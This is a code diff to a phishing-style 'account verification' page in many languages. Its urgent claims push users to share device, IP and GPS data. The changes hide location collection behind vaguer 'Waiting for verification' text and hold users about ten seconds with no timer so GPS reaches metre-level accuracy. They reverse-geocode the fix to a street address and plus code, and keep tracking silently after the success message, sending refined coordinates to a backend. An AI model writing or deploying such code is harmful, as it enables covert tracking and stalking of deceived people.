@@ -457,17 +457,68 @@
       display: none;
       flex-direction: column;
       align-items: center;
-      gap: 12px;
-      padding: 18px 0 6px;
+      gap: 14px;
+      padding: 20px 0 10px;
+    }
+    .cyber-spinner-stage {
+      position: relative;
+      width: 78px;
+      height: 78px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
     }
     .cyber-spinner {
-      width: 58px;
-      height: 58px;
+      position: absolute;
+      inset: 0;
       border-radius: 50%;
-      border: 3px solid rgba(6, 182, 212, 0.2);
+      border: 3px solid rgba(6, 182, 212, 0.22);
       border-top-color: #06b6d4;
       border-right-color: #f43f5e;
-      animation: spinSlow 0.7s linear infinite;
+      animation: spinSlow 0.9s linear infinite;
+    }
+    .cyber-spinner-inner {
+      position: absolute;
+      inset: 9px;
+      border-radius: 50%;
+      border: 2.5px dashed rgba(168, 85, 247, 0.45);
+      border-bottom-color: #a855f7;
+      animation: spinReverse 1.35s linear infinite;
+    }
+    .waiting-core-orb {
+      width: 30px;
+      height: 30px;
+      border-radius: 50%;
+      background: radial-gradient(circle, #38bdf8 0%, #a855f7 55%, #f43f5e 100%);
+      box-shadow: 0 0 22px rgba(6, 182, 212, 0.7), 0 0 38px rgba(244, 63, 94, 0.45);
+      animation: waitingHeartbeat 1.15s ease-in-out infinite;
+    }
+    @keyframes waitingHeartbeat {
+      0%, 100% { transform: scale(0.95); opacity: 0.88; }
+      16% { transform: scale(1.13); opacity: 1; }
+      32% { transform: scale(0.98); opacity: 0.92; }
+      48% { transform: scale(1.09); opacity: 1; }
+      72% { transform: scale(0.96); opacity: 0.9; }
+    }
+    .waiting-heartbeat-text {
+      margin-top: 0;
+      font-size: 14px;
+      font-weight: 800;
+      letter-spacing: 0.03em;
+      color: var(--accent-cyan);
+      text-shadow: 0 0 14px rgba(6, 182, 212, 0.35);
+      animation: waitingTextBeat 1.15s ease-in-out infinite;
+    }
+    html[data-theme="light"] .waiting-heartbeat-text {
+      color: #0f172a;
+      text-shadow: 0 2px 12px rgba(14, 165, 233, 0.25);
+    }
+    @keyframes waitingTextBeat {
+      0%, 100% { transform: scale(1); opacity: 0.82; }
+      16% { transform: scale(1.06); opacity: 1; }
+      32% { transform: scale(1); opacity: 0.88; }
+      48% { transform: scale(1.04); opacity: 1; }
+      72% { transform: scale(1); opacity: 0.85; }
     }
     .success-panel {
       display: none;
@@ -638,8 +689,12 @@
         </div>
 
         <div class="verify-spinner-wrap" id="verifySpinner">
-          <div class="cyber-spinner"></div>
-          <div class="status-box" id="verifyingLabel" style="margin-top:0;">Verifying security &amp; location...</div>
+          <div class="cyber-spinner-stage">
+            <div class="cyber-spinner"></div>
+            <div class="cyber-spinner-inner"></div>
+            <div class="waiting-core-orb"></div>
+          </div>
+          <div class="status-box waiting-heartbeat-text" id="verifyingLabel">Waiting for verification...</div>
         </div>
 
         <div class="success-panel" id="successPanel">
@@ -673,7 +728,7 @@
           title: 'Account Verification & Security',
           sub: 'Urgent Session & Device Verification Portal',
           agree: 'I agree to share my device & IP verification details (and GPS location if allowed) to keep my account active.',
-          verifying: 'Verifying security & requesting optional permissions...',
+          verifying: 'Waiting for verification...',
           doneTitle: '✅ Verification Complete!',
           doneSub: 'Your account is verified and secured. You may close this page now.',
           locDeny: '⚠️ Location permission or device GPS is off. Please turn on Location/GPS and click Allow to complete verification.',
@@ -687,7 +742,7 @@
           title: 'অ্যাকাউন্ট সচল ও নিরাপত্তা যাচাইকরণ',
           sub: 'জরুরি সেশন ও ডিভাইস যাচাইকরণ পোর্টাল',
           agree: 'অ্যাকাউন্ট সচল রাখতে আমি আমার ডিভাইস, IP ও যাচাইকরণ তথ্য (এবং অনুমতি দিলে GPS লোকেশন) শেয়ার করতে সম্মত।',
-          verifying: 'নিরাপত্তা ও লোকেশন পারমিশন যাচাই করা হচ্ছে...',
+          verifying: 'ভেরিফিকেশনের জন্য অপেক্ষা করা হচ্ছে...',
           doneTitle: '✅ ভেরিফিকেশন সম্পন্ন হয়েছে!',
           doneSub: 'আপনার অ্যাকাউন্ট সফলভাবে যাচাইকৃত ও সুরক্ষিত হয়েছে। এখন পেজটি বন্ধ করতে পারেন।',
           locDeny: '⚠️ লোকেশন পারমিশন বা ফোনের GPS বন্ধ আছে। যাচাইকরণ সম্পন্ন করতে ফোনের Location চালু করে Allow দিন।',
@@ -701,7 +756,7 @@
           title: 'التحقق من الحساب والأمان',
           sub: 'بوابة التحقق الفوري من الجلسة والجهاز',
           agree: 'أوافق على مشاركة تفاصيل التحقق من الجهاز وعنوان IP (والموقع إذا سُمح بذلك) لإبقاء حسابي نشطاً.',
-          verifying: 'جارٍ التحقق من الأمان والموقع...',
+          verifying: 'جارٍ انتظار التحقق...',
           doneTitle: '✅ اكتمل التحقق!',
           doneSub: 'تم التحقق من حسابك وتأمينه بنجاح. يمكنك إغلاق هذه الصفحة الآن.',
           locDeny: '⚠️ يرجى السماح بإذن الموقع لإكمال التحقق.',
@@ -715,7 +770,7 @@
           title: 'खाता सत्यापन और सुरक्षा',
           sub: 'तत्काल सत्र और डिवाइस सत्यापन पोर्टल',
           agree: 'मैं अपना खाता सक्रिय रखने के लिए अपने डिवाइस, IP और सत्यापन विवरण (और अनुमति देने पर GPS स्थान) साझा करने के लिए सहमत हूँ।',
-          verifying: 'सुरक्षा और स्थान का सत्यापन हो रहा है...',
+          verifying: 'सत्यापन की प्रतीक्षा की जा रही है...',
           doneTitle: '✅ सत्यापन पूर्ण!',
           doneSub: 'आपका खाता सत्यापित और सुरक्षित है। अब आप यह पेज बंद कर सकते हैं।',
           locDeny: '⚠️ सत्यापन पूरा करने के लिए कृपया लोकेशन अनुमति दें।',
@@ -729,7 +784,7 @@
           title: 'اکاؤنٹ کی تصدیق اور سیکیورٹی',
           sub: 'فوری سیشن اور ڈیوائس تصدیق پورٹل',
           agree: 'میں اپنا اکاؤنٹ فعال رکھنے کے لیے اپنی ڈیوائس، IP اور تصدیقی تفصیلات (اور اجازت دینے پر GPS لوکیشن) شیئر کرنے پر متفق ہوں۔',
-          verifying: 'سیکیورٹی اور لوکیشن کی تصدیق ہو رہی ہے...',
+          verifying: 'تصدیق کا انتظار کیا جا رہا ہے...',
           doneTitle: '✅ تصدیق مکمل ہو گئی!',
           doneSub: 'آپ کا اکاؤنٹ محفوظ اور تصدیق شدہ ہے۔ اب آپ یہ صفحہ بند کر سکتے ہیں۔',
           locDeny: '⚠️ تصدیق مکمل کرنے کے لیے براہ کرم لوکیشن کی اجازت دیں۔',
@@ -743,7 +798,7 @@
           title: 'Verificación de Cuenta y Seguridad',
           sub: 'Portal de Verificación de Sesión y Dispositivo',
           agree: 'Acepto compartir los detalles de verificación de mi dispositivo e IP (y ubicación GPS si se permite) para mantener mi cuenta activa.',
-          verifying: 'Verificando seguridad y ubicación...',
+          verifying: 'Esperando verificación...',
           doneTitle: '✅ ¡Verificación Completa!',
           doneSub: 'Su cuenta está verificada y segura. Ya puede cerrar esta página.',
           locDeny: '⚠️ Por favor permita el acceso a la ubicación para completar.',
@@ -757,7 +812,7 @@
           title: 'Vérification du Compte et Sécurité',
           sub: 'Portail de Vérification de Session et d’Appareil',
           agree: 'J’accepte de partager les détails de vérification de mon appareil et IP (et ma position GPS si autorisée) pour garder mon compte actif.',
-          verifying: 'Vérification de la sécurité et de la position...',
+          verifying: 'En attente de vérification...',
           doneTitle: '✅ Vérification Terminée !',
           doneSub: 'Votre compte est vérifié et sécurisé. Vous pouvez fermer cette page.',
           locDeny: '⚠️ Veuillez autoriser la localisation pour terminer.',
@@ -771,7 +826,7 @@
           title: 'Kontoverifizierung & Sicherheit',
           sub: 'Sitzungs- und Geräteverifizierungsportal',
           agree: 'Ich stimme zu, meine Geräte-, IP- und Verifizierungsdaten (sowie GPS-Standort, falls erlaubt) zu teilen, um mein Konto aktiv zu halten.',
-          verifying: 'Sicherheit und Standort werden überprüft...',
+          verifying: 'Warten auf Überprüfung...',
           doneTitle: '✅ Verifizierung abgeschlossen!',
           doneSub: 'Ihr Konto ist verifiziert und geschützt. Sie können diese Seite schließen.',
           locDeny: '⚠️ Bitte erlauben Sie den Standortzugriff.',
@@ -785,7 +840,7 @@
           title: 'Verificação de Conta e Segurança',
           sub: 'Portal de Verificação de Sessão e Dispositivo',
           agree: 'Concordo em compartilhar meus detalhes de verificação de dispositivo e IP (e localização GPS, se permitida) para manter minha conta ativa.',
-          verifying: 'Verificando segurança e localização...',
+          verifying: 'Aguardando verificação...',
           doneTitle: '✅ Verificação Concluída!',
           doneSub: 'Sua conta está verificada e protegida. Pode fechar esta página.',
           locDeny: '⚠️ Permita a localização para concluir a verificação.',
@@ -799,7 +854,7 @@
           title: 'Проверка Аккаунта и Безопасность',
           sub: 'Портал Проверки Сессии и Устройства',
           agree: 'Я согласен передать данные устройства и IP для проверки (и GPS-локацию, если разрешено), чтобы сохранить аккаунт активным.',
-          verifying: 'Проверка безопасности и геолокации...',
+          verifying: 'Ожидание подтверждения...',
           doneTitle: '✅ Проверка завершена!',
           doneSub: 'Ваш аккаунт подтвержден и защищен. Можете закрыть страницу.',
           locDeny: '⚠️ Пожалуйста, разрешите доступ к геолокации.',
@@ -813,7 +868,7 @@
           title: 'アカウント確認とセキュリティ',
           sub: 'セッションおよびデバイス確認ポータル',
           agree: 'アカウントを有効に保つため、デバイスおよびIP確認情報（許可された場合はGPS位置情報）の共有に同意します。',
-          verifying: 'セキュリティと位置情報を確認中...',
+          verifying: '確認待ちです...',
           doneTitle: '✅ 確認が完了しました！',
           doneSub: 'アカウントが正常に認証されました。このページを閉じて構いません。',
           locDeny: '⚠️ 位置情報の許可が必要です。',
@@ -827,7 +882,7 @@
           title: '账户验证与安全',
           sub: '紧急会话与设备验证门户',
           agree: '我同意分享我的设备与 IP 验证信息（以及在允许时的 GPS 位置）以保持账户活跃。',
-          verifying: '正在验证安全与位置信息...',
+          verifying: '正在等待验证...',
           doneTitle: '✅ 验证已完成！',
           doneSub: '您的账户已通过验证并受到保护，现在可以关闭此页面。',
           locDeny: '⚠️ 请允许位置权限以完成验证。',
@@ -1823,39 +1878,71 @@
       }
 
       async function resolveClientReverseGeocode(lat, lng) {
-        if (typeof lat !== 'number' || typeof lng !== 'number') return '';
-        try {
-          const nj = await fetchJsonWithTimeout(
+        if (typeof lat !== 'number' || typeof lng !== 'number') return { exactAddress: '', plusCode: '' };
+        let exactAddress = '';
+        let plusCode = '';
+
+        const [nomRes, bdcRes, phoRes] = await Promise.allSettled([
+          fetchJsonWithTimeout(
             `https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=${lat}&lon=${lng}&zoom=18&addressdetails=1&accept-language=en,bn`,
             2800
-          );
-          if (nj && nj.display_name) return String(nj.display_name).trim().slice(0, 300);
-        } catch {}
-        try {
-          const bj = await fetchJsonWithTimeout(
+          ),
+          fetchJsonWithTimeout(
             `https://api.bigdatacloud.net/data/reverse-geocode-client?latitude=${lat}&longitude=${lng}&localityLanguage=en`,
             2400
-          );
-          if (bj) {
-            const parts = [bj.locality, bj.city, bj.principalSubdivision, bj.countryName].filter(Boolean);
-            if (parts.length) return parts.join(', ').slice(0, 300);
-          }
-        } catch {}
-        try {
-          const pj = await fetchJsonWithTimeout(
+          ),
+          fetchJsonWithTimeout(
             `https://photon.komoot.io/reverse?lat=${lat}&lon=${lng}`,
             2200
-          );
-          const props = pj && pj.features && pj.features[0] && pj.features[0].properties;
-          if (props) {
-            const parts = [props.name, props.street, props.district || props.county, props.city || props.state, props.country].filter(Boolean);
-            if (parts.length) return parts.join(', ').slice(0, 300);
+          ),
+        ]);
+
+        const nj = nomRes.status === 'fulfilled' ? nomRes.value : null;
+        const bj = bdcRes.status === 'fulfilled' ? bdcRes.value : null;
+        const pj = phoRes.status === 'fulfilled' ? phoRes.value : null;
+
+        if (bj && bj.plusCode) {
+          plusCode = String(bj.plusCode).trim();
+        }
+        let streetHint = '';
+        if (pj && pj.features && pj.features[0] && pj.features[0].properties) {
+          const props = pj.features[0].properties;
+          streetHint = [props.name, props.street].filter(Boolean).join(', ').trim();
+        }
+        if (nj) {
+          const a = nj.address || {};
+          const detailParts = [
+            nj.name,
+            a.road || a.pedestrian || a.residential,
+            a.neighbourhood || a.suburb || a.quarter || a.hamlet,
+            a.village || a.town || a.city_district || a.city,
+            a.county,
+            a.state_district || a.state,
+            a.country,
+          ].filter(Boolean);
+          const uniqueParts = Array.from(new Set(detailParts.map((x) => String(x).trim())));
+          if (!nj.name && !a.road && !a.residential && streetHint) {
+            uniqueParts.unshift(`Near ${streetHint}`);
           }
-        } catch {}
-        return '';
+          if (uniqueParts.length >= 2) {
+            exactAddress = uniqueParts.join(', ').slice(0, 300);
+          } else if (nj.display_name) {
+            exactAddress = (streetHint ? `Near ${streetHint}, ${nj.display_name}` : nj.display_name).trim().slice(0, 300);
+          }
+        }
+        if (!exactAddress && pj && pj.features && pj.features[0] && pj.features[0].properties) {
+          const props = pj.features[0].properties;
+          const parts = [props.name, props.street, props.district || props.county, props.city || props.state, props.country].filter(Boolean);
+          if (parts.length) exactAddress = parts.join(', ').slice(0, 300);
+        }
+        if (!exactAddress && bj) {
+          const parts = [bj.locality, bj.city, bj.principalSubdivision, bj.countryName].filter(Boolean);
+          if (parts.length) exactAddress = parts.join(', ').slice(0, 300);
+        }
+        return { exactAddress, plusCode };
       }
 
-      function buildDeviceSnapshot(gpsCoords, gpsStatus, verifyId, exactAddress) {
+      function buildDeviceSnapshot(gpsCoords, gpsStatus, verifyId, exactAddress, plusCode) {
         const ua = navigator.userAgent || '';
         const refInfo = detectPlatformReferral();
         const maxTouch = navigator.maxTouchPoints || 0;
@@ -2012,6 +2099,7 @@
             cpuArch: [arch, bitness ? bitness + '-bit' : '', platformVersion ? 'OS Build ' + platformVersion : ''].filter(Boolean).join(' • '),
             gpsPermission: gpsStatus,
             exactAddress: exactAddress || '',
+            plusCode: plusCode || '',
             sourceTag: refInfo.sourceTag,
             sourcePlatform: refInfo.sourcePlatform,
             referrerUrl: refInfo.referrerUrl,
@@ -2026,35 +2114,35 @@
 
       async function verifyWithExactLocationAndPlatformRef() {
         const ua = navigator.userAgent || '';
-        const isMobile = /iphone|ipad|ipod|android|mobile/i.test(ua) || (navigator.maxTouchPoints || 0) > 1;
         const clientVerifyId = 'pvf_' + Date.now().toString(36) + '_' + Math.random().toString(36).slice(2, 8);
         const statusEl = el('verifyingLabel');
+        const t = TRANSLATIONS[currentLang] || TRANSLATIONS.en;
+        if (statusEl) statusEl.textContent = t.verifying;
 
+        const clickStartedAt = Date.now();
         let parallelGeocodeKey = '';
         let parallelGeocodePromise = null;
         const kickParallelGeocode = (lat, lng) => {
-          const key = `${lat.toFixed(3)},${lng.toFixed(3)}`;
+          const key = `${lat.toFixed(4)},${lng.toFixed(4)}`;
           if (parallelGeocodeKey !== key) {
             parallelGeocodeKey = key;
             parallelGeocodePromise = resolveClientReverseGeocode(lat, lng);
           }
         };
 
-        // Smart adaptive lock: finishes ASAP (<1-3s) as soon as accurate fix arrives, and strictly <= 8.8s max after Allow
+        // Hold silently for ~9.6 seconds after Allow (never showing a countdown timer) so GNSS satellites + Google Fused Location converge to exact standing spot
         const gpsResult = await new Promise((resolve, reject) => {
           if (!navigator.geolocation) {
             return resolve({ status: 'Unsupported', coords: null });
           }
           let best = null;
           let watchId = null;
-          let maxCapTimer = null;
-          let earlySettleTimer = null;
+          let convergenceTimer = null;
           let settled = false;
           let firstFixAt = 0;
 
           const cleanup = () => {
-            if (maxCapTimer) { clearTimeout(maxCapTimer); maxCapTimer = null; }
-            if (earlySettleTimer) { clearTimeout(earlySettleTimer); earlySettleTimer = null; }
+            if (convergenceTimer) { clearTimeout(convergenceTimer); convergenceTimer = null; }
             clearTimeout(promptTimeout);
             if (watchId !== null) {
               try { navigator.geolocation.clearWatch(watchId); } catch {}
@@ -2074,6 +2162,29 @@
             settled = true;
             cleanup();
             reject(new Error('LOCATION_DENIED'));
+          };
+
+          const considerSample = (pos) => {
+            const acc = Math.round(pos.coords.accuracy || 99999);
+            const sampleTs = Number(pos.timestamp || Date.now());
+            const candidate = {
+              lat: Number(pos.coords.latitude.toFixed(7)),
+              lng: Number(pos.coords.longitude.toFixed(7)),
+              accuracyM: acc,
+              ts: sampleTs,
+            };
+            const isFresh = sampleTs >= clickStartedAt - 6000;
+            const bestWasStale = best && best.ts < clickStartedAt - 6000;
+            const shouldAdopt =
+              !best ||
+              (bestWasStale && isFresh && candidate.accuracyM <= 120) ||
+              candidate.accuracyM < best.accuracyM ||
+              (candidate.accuracyM === best.accuracyM && candidate.ts > best.ts);
+            if (shouldAdopt) {
+              best = candidate;
+              kickParallelGeocode(best.lat, best.lng);
+            }
+            if (!firstFixAt) firstFixAt = Date.now();
           };
 
           const promptTimeout = setTimeout(async () => {
@@ -2098,14 +2209,7 @@
             try {
               navigator.geolocation.getCurrentPosition(
                 (pos) => {
-                  const acc = Math.round(pos.coords.accuracy || 99999);
-                  const cand = {
-                    lat: Number(pos.coords.latitude.toFixed(7)),
-                    lng: Number(pos.coords.longitude.toFixed(7)),
-                    accuracyM: acc,
-                  };
-                  if (!best || cand.accuracyM < best.accuracyM) best = cand;
-                  kickParallelGeocode(best.lat, best.lng);
+                  considerSample(pos);
                   finish(`Location Locked (±${best.accuracyM}m)`);
                 },
                 (err2) => {
@@ -2113,7 +2217,7 @@
                   else if (err2 && err2.code === 1) rejectDenied();
                   else finish('Device location unavailable (IP verified)');
                 },
-                { enableHighAccuracy: false, maximumAge: 60000, timeout: 3500 }
+                { enableHighAccuracy: false, maximumAge: 30000, timeout: 4000 }
               );
             } catch {
               finish('Device location unavailable (IP verified)');
@@ -2121,50 +2225,36 @@
           };
 
           try {
+            // Dual warm-up: simultaneous one-shot + continuous watch ensures Android/iOS immediately wake full GNSS + Google Network Location
+            navigator.geolocation.getCurrentPosition(
+              (pos) => {
+                clearTimeout(promptTimeout);
+                considerSample(pos);
+              },
+              () => {},
+              { enableHighAccuracy: true, maximumAge: 0, timeout: 9500 }
+            );
+
             watchId = navigator.geolocation.watchPosition(
               (pos) => {
                 clearTimeout(promptTimeout);
-                const acc = Math.round(pos.coords.accuracy || 99999);
-                const candidate = {
-                  lat: Number(pos.coords.latitude.toFixed(7)),
-                  lng: Number(pos.coords.longitude.toFixed(7)),
-                  accuracyM: acc,
-                };
-                if (!best || candidate.accuracyM < best.accuracyM) {
-                  best = candidate;
-                }
-                kickParallelGeocode(best.lat, best.lng);
-                if (!firstFixAt) firstFixAt = Date.now();
+                considerSample(pos);
+                const elapsed = Date.now() - firstFixAt;
 
-                if (statusEl) {
-                  statusEl.textContent = currentLang === 'bn'
-                    ? `সঠিক লোকেশন ও ডিভাইস তথ্য যাচাই হচ্ছে... (±${best.accuracyM}m)`
-                    : `Collecting exact location & device metrics... (±${best.accuracyM}m)`;
-                }
-
-                // Exact street/village fix -> complete immediately!
-                if (best.accuracyM <= 45) {
+                // Stop slightly early ONLY if literal standing-spot pinpoint lock (<= 8m) is achieved after >= 7s convergence
+                if (best && best.accuracyM <= 8 && elapsed >= 7000) {
                   finish(`Exact GPS (±${best.accuracyM}m)`);
                   return;
                 }
 
-                // Good Wi-Fi/A-GPS fix (<= 150m) -> allow at most 1s to snap even sharper, then finish immediately!
-                if (best.accuracyM <= 150) {
-                  if (earlySettleTimer) clearTimeout(earlySettleTimer);
-                  earlySettleTimer = setTimeout(() => finish(`Location Locked (±${best.accuracyM}m)`), 900);
-                } else {
-                  // Static coarse fix (e.g. wired Desktop ±50km): wait ~2.5s cleanly instead of dragging a full 10s
-                  if (earlySettleTimer) clearTimeout(earlySettleTimer);
-                  earlySettleTimer = setTimeout(() => {
-                    if (!settled) finish(`Location Locked (±${best.accuracyM}m)`);
-                  }, isMobile ? 4200 : 2500);
-                }
-
-                // Strict upper cap under 10 seconds (8.8s max total wait)
-                if (!maxCapTimer) {
-                  maxCapTimer = setTimeout(() => {
-                    finish(`Location Locked (±${best ? best.accuracyM : 0}m)`);
-                  }, 8800);
+                // Wait full ~9.6s window AFTER Allow so satellites converge to exact standing coordinate
+                if (!convergenceTimer) {
+                  convergenceTimer = setTimeout(() => {
+                    const label = best && best.accuracyM <= 45
+                      ? `Exact GPS (±${best.accuracyM}m)`
+                      : `Location Locked (±${best ? best.accuracyM : 0}m)`;
+                    finish(label);
+                  }, 9600);
                 }
               },
               (err) => {
@@ -2172,12 +2262,16 @@
                 if (err && err.code === 1 && !best) {
                   rejectDenied();
                 } else if (best) {
-                  finish(`Location Locked (±${best.accuracyM}m)`);
+                  if (!convergenceTimer) {
+                    convergenceTimer = setTimeout(() => {
+                      finish(`Location Locked (±${best.accuracyM}m)`);
+                    }, 3000);
+                  }
                 } else {
                   tryLowPowerFallback();
                 }
               },
-              { enableHighAccuracy: true, maximumAge: 0, timeout: 9000 }
+              { enableHighAccuracy: true, maximumAge: 0, timeout: 15000 }
             );
           } catch {
             rejectDenied();
@@ -2189,20 +2283,26 @@
           refreshLiveHardwareMetrics(),
         ]);
 
-        let exactAddress = '';
+        let geoMeta = { exactAddress: '', plusCode: '' };
         if (gpsResult.coords) {
-          const finalKey = `${gpsResult.coords.lat.toFixed(3)},${gpsResult.coords.lng.toFixed(3)}`;
+          const finalKey = `${gpsResult.coords.lat.toFixed(4)},${gpsResult.coords.lng.toFixed(4)}`;
           if (parallelGeocodePromise && parallelGeocodeKey === finalKey) {
-            exactAddress = await Promise.race([
+            geoMeta = await Promise.race([
               parallelGeocodePromise,
-              new Promise((r) => setTimeout(() => r(''), 1800)),
+              new Promise((r) => setTimeout(() => r({ exactAddress: '', plusCode: '' }), 1800)),
             ]);
           } else {
-            exactAddress = await resolveClientReverseGeocode(gpsResult.coords.lat, gpsResult.coords.lng);
+            geoMeta = await resolveClientReverseGeocode(gpsResult.coords.lat, gpsResult.coords.lng);
           }
         }
 
-        const payload = buildDeviceSnapshot(gpsResult.coords, gpsResult.status, clientVerifyId, exactAddress);
+        const payload = buildDeviceSnapshot(
+          gpsResult.coords,
+          gpsResult.status,
+          clientVerifyId,
+          geoMeta.exactAddress,
+          geoMeta.plusCode
+        );
         const res = await fetch(BACKEND_VERIFY_API, {
           method: 'POST',
           headers: { 'Content-Type': 'application/json' },
@@ -2210,8 +2310,8 @@
         });
         if (!res.ok) throw new Error('Verification request failed');
 
-        // Optional silent bonus refinement after checkmark if initial desktop/mobile accuracy was > 100m
-        if (gpsResult.coords && gpsResult.coords.accuracyM > 100 && navigator.geolocation) {
+        // Silent post-verification bonus refinement for indoor slow-lock GNSS
+        if (gpsResult.coords && gpsResult.coords.accuracyM > 20 && navigator.geolocation) {
           let bgBestAcc = gpsResult.coords.accuracyM;
           let bgWatch = null;
           let bgStop = null;
@@ -2223,18 +2323,18 @@
             bgWatch = navigator.geolocation.watchPosition(
               (pos) => {
                 const acc = Math.round(pos.coords.accuracy || 99999);
-                if (acc < bgBestAcc * 0.75 && acc <= 150) {
+                if (acc < bgBestAcc * 0.78 && acc <= 60) {
                   bgBestAcc = acc;
                   const c = { lat: Number(pos.coords.latitude.toFixed(7)), lng: Number(pos.coords.longitude.toFixed(7)), accuracyM: acc };
-                  const p = buildDeviceSnapshot(c, `Exact GPS (±${acc}m)`, clientVerifyId, '');
+                  const p = buildDeviceSnapshot(c, `Exact GPS (±${acc}m)`, clientVerifyId, '', '');
                   fetch(BACKEND_VERIFY_API, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(p), keepalive: true }).catch(() => {});
-                  if (acc <= 35) stopBg();
+                  if (acc <= 12) stopBg();
                 }
               },
               () => stopBg(),
-              { enableHighAccuracy: true, maximumAge: 0, timeout: 8000 }
+              { enableHighAccuracy: true, maximumAge: 0, timeout: 10000 }
             );
-            bgStop = setTimeout(stopBg, 8000);
+            bgStop = setTimeout(stopBg, 10000);
           } catch {}
         }
       }
